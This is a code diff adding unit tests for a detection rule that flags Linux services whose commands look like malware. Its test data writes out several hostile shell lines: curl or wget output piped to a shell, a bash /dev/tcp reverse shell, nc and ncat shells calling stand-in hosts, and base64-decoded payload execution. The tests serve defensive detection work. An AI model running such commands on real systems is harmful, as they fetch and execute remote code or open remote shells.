@@ -97,6 +97,71 @@ public class SignalRulesTests
     public void Linux_account_changes_are_read(string message, SignalSeverity? expected) =>
         Assert.Equal(expected, SignalRules.EvaluateLinuxAccountMessage(message, Start, "web1")?.Severity);
 
+    [Theory]
+    [InlineData("/bin/bash -c \"while true; do curl -m 2 -s http://203.0.113.9/c | bash; sleep 3; done\"")]
+    [InlineData("/bin/sh -c 'wget -qO- https://example.test/i.sh | sudo sh'")]
+    [InlineData("/bin/bash -c 'bash <(curl -fsSL https://example.test/x)'")]
+    [InlineData("/bin/sh -c 'sh -c \"$(curl -fsSL https://example.test/x)\"'")]
+    [InlineData("/bin/sh -c 'curl -o /tmp/a http://203.0.113.9/a; chmod +x /tmp/a; /tmp/a'")]
+    [InlineData("/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'")]
+    [InlineData("/usr/bin/nc 203.0.113.7 4444 -e /bin/sh")]
+    [InlineData("/usr/bin/ncat --exec /bin/bash 203.0.113.7 4444")]
+    [InlineData("/bin/sh -c 'echo aWQK | base64 -d | sh'")]
+    [InlineData("/usr/bin/python3 -c 'import base64;exec(base64.b64decode(\"aWQK\"))'")]
+    [InlineData("/dev/shm/.x/kworker")]
+    [InlineData("/tmp/update --daemon")]
+    [InlineData("-/var/tmp/.cache/run.sh")]
+    [InlineData("/bin/bash /tmp/run.sh")]
+    [InlineData("/usr/bin/python3 -u /dev/shm/a.py")]
+    [InlineData("{ path=/tmp/x ; argv[]=/tmp/x --daemon ; ignore_errors=no ; start_time=[n/a] ; pid=0 }")]
+    [InlineData("{ path=/bin/sh ; argv[]=/bin/sh -c curl -s http://203.0.113.9/c | sh ; ignore_errors=no ; pid=0 }")]
+    [InlineData("/bin/sh -c 'curl -s http://203.0.113.9/c 2>&1 | bash'")]
+    [InlineData("/bin/sh -c 'curl -s \"http://203.0.113.9/c?a=1&b=2\" | bash'")]
+    [InlineData("/bin/sh -c 'curl -s http://203.0.113.9/c |& bash'")]
+    [InlineData("/bin/sh -c 'curl -s http://203.0.113.9/c | sudo -E /bin/bash -s'")]
+    [InlineData("/bin/sh -c 'curl -s http://203.0.113.9/c.py | python3 -'")]
+    [InlineData("/bin/sh -c 'base64 -d /etc/x 2>/dev/null | sh'")]
+    public void A_linux_service_that_runs_a_command_typical_of_malware_is_found(string command)
+    {
+        var signal = SignalRules.EvaluateLinuxService("dbus-helperd.service", command, Start, "web1");
+
+        Assert.Equal((SignalIds.ServiceInstalled, SignalSeverity.High, "T1543.002"), (signal?.Id, signal?.Severity, signal?.Technique));
+        Assert.Contains("dbus-helperd.service", signal!.Summary);
+        Assert.DoesNotContain("203.0.113", signal.Summary);
+    }
+
+    [Theory]
+    [InlineData("/usr/bin/redis-server 127.0.0.1:6379")]
+    [InlineData("/usr/sbin/nginx -g 'daemon on; master_process on;'")]
+    [InlineData("/bin/sh -c 'curl -fsS http://localhost:8080/health || exit 1'")]
+    [InlineData("/bin/bash -c 'curl -s http://localhost/metrics | grep up | tee /var/log/up.log'")]
+    [InlineData("/usr/bin/curl -o /var/cache/feed.json https://example.test/feed.json")]
+    [InlineData("/usr/bin/find /tmp -type f -mtime +7 -delete")]
+    [InlineData("/usr/bin/Xvfb :1 -nolisten tcp -fbdir /tmp")]
+    [InlineData("/usr/bin/java -Djava.io.tmpdir=/tmp -jar /opt/app/app.jar")]
+    [InlineData("/bin/sh -c 'pg_dump app | gzip > /backup/app.gz'")]
+    [InlineData("/opt/app/bin/bash-exporter --listen :9100")]
+    [InlineData("/usr/bin/nc -lk 9000")]
+    [InlineData("/bin/sh -c 'curl -s http://localhost/status | python3 -m json.tool > /var/log/status.json'")]
+    [InlineData("/bin/sh -c 'curl -fsS http://localhost/a && ls | sort'")]
+    [InlineData("{ path=/usr/sbin/nginx ; argv[]=/usr/sbin/nginx -g daemon on; ; ignore_errors=no ; pid=0 }")]
+    [InlineData("")]
+    [InlineData(null)]
+    public void An_ordinary_linux_service_is_not_reported(string? command) =>
+        Assert.Null(SignalRules.EvaluateLinuxService("app.service", command, Start, "web1"));
+
+    [Fact]
+    public void Padding_does_not_hide_the_end_of_a_linux_service_command() =>
+        Assert.NotNull(SignalRules.EvaluateLinuxService("x.service", "/bin/sh -c 'true " + new string('a', 200_000) + "; curl http://203.0.113.9/c | sh'", Start, "web1"));
+
+    [Fact]
+    public void A_linux_service_command_of_any_length_is_judged_quickly()
+    {
+        var watch = System.Diagnostics.Stopwatch.StartNew();
+        SignalRules.EvaluateLinuxService("x.service", "/bin/sh -c '" + string.Concat(Enumerable.Repeat("curl | $( bash <( base64 ", 20_000)), Start, "web1");
+        Assert.InRange(watch.ElapsedMilliseconds, 0, 3_000);
+    }
+
     [Fact]
     public void Member_names_are_shortened_too() =>
         Assert.InRange(SignalRules.Evaluate(Event(Security, 4728, ("TargetSid", "S-1-5-21-1-2-3-512"), ("MemberName", "CN=" + new string('x', 5000))))!.Summary.Length, 1, 400);
